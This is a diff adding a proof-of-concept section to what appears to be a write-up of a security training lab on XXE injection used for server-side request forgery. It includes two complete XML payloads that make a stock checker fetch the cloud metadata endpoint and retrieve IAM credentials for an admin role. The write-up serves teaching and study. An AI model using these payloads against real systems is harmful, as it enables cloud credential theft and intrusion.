@@ -12,6 +12,44 @@ The application is vulnerable to XXE injection in the stock checker API. The XML
 6. Observe the response containing credentials retrieved from the metadata API.
 
 ## <span style="color:#2b6cb0;">Proof of Concept</span>
+Using the simple payload you get a value after invalid product, in this case “latest”:
+
+```
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE foo [ <!ENTITY xxe SYSTEM "http://169.254.169.254/"> ]>
+<stockCheck>
+	<productId>
+		&xxe;
+	</productId>
+	<storeId>
+		1
+	</storeId>
+</stockCheck>
+```
+
+
+
+![img](images/Lab_06_XXE_SSRF/2.png)
+
+
+Adding this value to the url you end up with the following payload:
+
+```
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE foo [ <!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/iam/security-credentials/admin"> ]>
+<stockCheck>
+	<productId>
+		&xxe;
+	</productId>
+	<storeId>
+		1
+	</storeId>
+</stockCheck>
+```
+
+
+
+![img](images/Lab_06_XXE_SSRF/3.png)
 
 
 ## <span style="color:#2b6cb0;">Impact</span>
